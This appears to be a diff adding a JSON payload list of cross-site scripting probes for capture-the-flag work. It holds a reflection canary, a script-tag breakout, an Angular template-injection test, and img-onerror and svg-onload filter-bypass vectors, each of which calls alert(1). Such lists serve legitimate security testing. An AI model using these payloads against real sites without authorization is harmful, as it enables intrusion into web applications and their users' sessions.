@@ -1,0 +1,31 @@
+{
+  "name": "XSS Quick Probes",
+  "description": "High-value CTF payloads for context discovery and filter bypass.",
+  "payloads": [
+    {
+      "name": "Basic Canary",
+      "payload": "sec_tool_canary_1337",
+      "purpose": "Find where the parameter reflects without triggering WAFs."
+    },
+    {
+      "name": "Standard Tag Break",
+      "payload": "'\"><script>alert(1)</script>",
+      "purpose": "Standard HTML body/attribute breakout."
+    },
+    {
+      "name": "Angular Expression",
+      "payload": "{{7*7}}",
+      "purpose": "Test for client-side template injection (CSTI) in Angular apps like Juice Shop."
+    },
+    {
+      "name": "Image Error Vector",
+      "payload": "<img src=x onerror=alert(1)>",
+      "purpose": "Bypass basic <script> tag filters."
+    },
+    {
+      "name": "SVG Vector",
+      "payload": "<svg/onload=alert(1)>",
+      "purpose": "Bypass filters looking for spaces or standard HTML tags."
+    }
+  ]
+}
